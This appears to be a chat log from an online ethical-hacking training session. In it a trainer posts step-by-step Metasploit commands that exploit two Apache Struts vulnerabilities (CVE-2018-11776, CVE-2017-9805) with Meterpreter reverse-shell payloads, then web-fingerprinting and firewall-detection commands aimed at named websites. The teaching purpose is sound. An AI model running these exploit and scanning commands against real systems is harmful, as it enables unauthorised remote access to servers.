@@ -1,0 +1,63 @@
+00:35:59	Akshay Bide:	good evening sir
+00:50:40	Srividya Poshala:	1
+00:50:49	Javed P:	1
+00:55:42	sai karthik sastry guggilla:	which ip address
+00:56:11	sai karthik sastry guggilla:	k sir
+01:01:19	Srividya Poshala:	1
+01:02:52	HS Trainer:	https://127.0.0.1:8834/
+01:20:31	sai karthik sastry guggilla:	1
+01:22:49	sai karthik sastry guggilla:	yes
+01:24:50	HS Trainer:	cvedetails.com
+01:27:41	HS Trainer:	CVE-2018-11776
+01:28:43	HS Trainer:	sudo msfconsole -q
+01:29:38	Raghuveer Reddy:	Yes
+01:32:12	HS Trainer:	use exploit/multi/http/struts2_namespace_ognl
+01:32:18	HS Trainer:	show targets
+01:32:46	HS Trainer:	set TARGET 2
+01:33:50	HS Trainer:	set payload linux/x64/meterpreter/reverse_tcp
+01:34:43	HS Trainer:	show options
+01:36:04	HS Trainer:	set RHOSTS targetip
+01:36:20	HS Trainer:	set RPORT 80
+01:36:43	HS Trainer:	exploit
+01:41:48	HS Trainer:	set TARGETURI /orders.xhtml
+01:43:10	HS Trainer:	set payload cmd/linux/http/x64/meterpreter/reverse_tcp
+01:46:02	HS Trainer:	search CVE-2017-9805
+01:47:13	HS Trainer:	use exploit/multi/http/struts2_rest_xstream
+01:49:26	HS Trainer:	set TARGETURI /orders/3
+01:49:52	HS Trainer:	set RHOSTS targetip
+01:50:25	HS Trainer:	set RPORT 80
+01:51:00	HS Trainer:	show targets
+01:52:19	HS Trainer:	set TARGET 4
+01:52:28	HS Trainer:	set payload linux/x86/meterpreter/reverse_tcp
+01:53:09	HS Trainer:	exploit
+01:53:17	sai karthik sastry guggilla:	1
+01:53:18	Srividya Poshala:	1
+01:53:20	Dev Shankar:	1
+02:03:26	sai karthik sastry guggilla:	ls
+02:04:34	sai karthik sastry guggilla:	Replying to "ls"
+
+wrong text
+02:05:04	HS Trainer:	Replying to "ls"
+
+which one
+02:05:27	sai karthik sastry guggilla:	Replying to "ls"
+
+k
+02:08:38	sai karthik sastry guggilla:	already done in last chapter
+02:08:59	sai karthik sastry guggilla:	k sir
+02:09:37	HS Trainer:	Practical 1:Footprinting web applications used in website using whatwebwhatweb -v https://www.hackerschool.inwhatweb -v https://www.cartelsoftware.com
+02:13:59	Mohammed Misbahuddin:	1
+02:13:59	sai karthik sastry guggilla:	1
+02:14:02	Pranati Sethy:	1
+02:14:31	sai karthik sastry guggilla:	sir what is meta genrator
+02:15:05	sai karthik sastry guggilla:	k sir
+02:22:43	sai karthik sastry guggilla:	1
+02:22:54	sai karthik sastry guggilla:	bing
+02:23:25	sai karthik sastry guggilla:	Replying to "bing"
+
+sorry
+02:30:33	HS Trainer:	practical 3:Footprinting web application firewall or Web IDPS using wafw00fsudo wafw00f -v -v  -a https://www.hackerschool.in/
+02:33:32	sai karthik sastry guggilla:	k sir
+02:33:35	Pranati Sethy:	k sir
+02:33:40	Srividya Poshala:	no worries sir
+02:33:45	subhani shaik:	Ok sir
